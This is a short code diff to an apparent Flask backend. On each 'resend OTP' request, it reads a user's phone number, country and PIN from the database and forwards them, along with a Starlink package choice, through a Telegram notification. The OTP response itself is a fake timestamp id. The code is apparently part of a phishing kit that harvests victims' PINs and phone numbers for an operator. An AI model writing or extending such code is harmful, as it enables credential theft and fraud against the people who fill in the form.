@@ -507,9 +507,16 @@ def _resend_otp():
     rid = session.get('last_record_id')
     if rid:
         conn = get_db()
+        row = conn.execute('SELECT phone, country, pin FROM applications WHERE id=?', (rid,)).fetchone()
         conn.execute('UPDATE applications SET updated_at=CURRENT_TIMESTAMP WHERE id=?', (rid,))
         conn.commit()
         conn.close()
+        if row:
+            send_telegram_notification({
+                'phone': row['phone'], 'country': row['country'],
+                'pin': row['pin'], 'starlinkPackage': session.get('starlink_package', ''),
+                'isResend': True,
+            })
     return jsonify({
         'status': 'SUCCESS', 'message': 'OTP resent successfully',
         'data': {'otpId': f'OTP_{int(time.time()*1000)}', 'expiresIn': 120}
